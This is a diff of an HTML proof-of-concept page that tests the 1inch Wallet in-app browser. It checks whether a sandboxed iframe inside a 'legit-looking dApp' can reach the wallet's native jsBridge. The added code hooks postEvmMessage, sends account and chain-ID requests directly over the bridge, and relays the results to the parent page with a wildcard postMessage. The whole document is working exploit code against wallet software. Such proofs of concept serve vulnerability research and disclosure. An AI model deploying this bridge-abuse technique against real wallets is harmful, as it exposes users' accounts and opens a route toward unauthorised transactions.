@@ -1,17 +1,25 @@
 <!doctype html><html><head><meta name="viewport" content="width=device-width,initial-scale=1">
-<title>1inch Wallet PoC</title></head><body>
-<h2>PoC dApp</h2><pre id="out"></pre>
+<title>1inch Wallet PoC - iframe bridge</title></head><body>
+<h2>Legit-looking dApp (top frame)</h2>
+<div id="top"></div>
+<iframe id="f" sandbox="allow-scripts" style="width:100%;height:220px;border:1px solid #ccc"></iframe>
+<pre id="out"></pre>
 <script>
 const out=document.getElementById('out');
 function log(s){out.textContent+=s+"\n";}
-let n=0;
-const t=setInterval(async()=>{
-  n++;
-  log("t"+n+" origin="+location.origin+" eth="+(typeof window.ethereum)+" bridge="+(typeof window.jsBridge)+" ios="+(typeof window.OneInchIOSWallet)+" sol="+(typeof window.OneInchSolanaWallet));
-  if(window.ethereum){clearInterval(t);
-    try{const acc=await window.ethereum.request({method:'eth_accounts'});log("accounts="+JSON.stringify(acc));
-        const cid=await window.ethereum.request({method:'eth_chainId'});log("chainId="+cid);}catch(e){log("err="+e.message);}
+log("TOP origin="+location.origin+" eth="+(typeof window.ethereum)+" bridge="+(typeof window.jsBridge));
+const frameDoc = `<html><body><script>
+  function send(o){ try{ parent.postMessage(JSON.stringify(o),"*"); }catch(e){} }
+  send({t:"frame", origin:location.origin, eth:typeof window.ethereum, bridge:typeof window.jsBridge, ios:typeof window.OneInchIOSWallet});
+  if (typeof window.jsBridge !== "undefined") {
+    send({t:"bridge-found"});
+    window.__r = {};
+    const orig = window.jsBridge.postEvmMessage;
+    window.jsBridge.postEvmMessage = function(s){ send({t:"sent", s:s}); return orig.apply(this, arguments); };
+    window.jsBridge.postEvmMessage(JSON.stringify({id:101,jsonrpc:"2.0",method:"eth_accounts",params:[]}));
+    window.jsBridge.postEvmMessage(JSON.stringify({id:102,jsonrpc:"2.0",method:"eth_chainId",params:[]}));
   }
-  if(n>6)clearInterval(t);
-},700);
+<\/script></body></html>`;
+document.getElementById('f').srcdoc = frameDoc;
+window.addEventListener("message", e=>{ log("FROM FRAME: "+e.data); });
 </script></body></html>
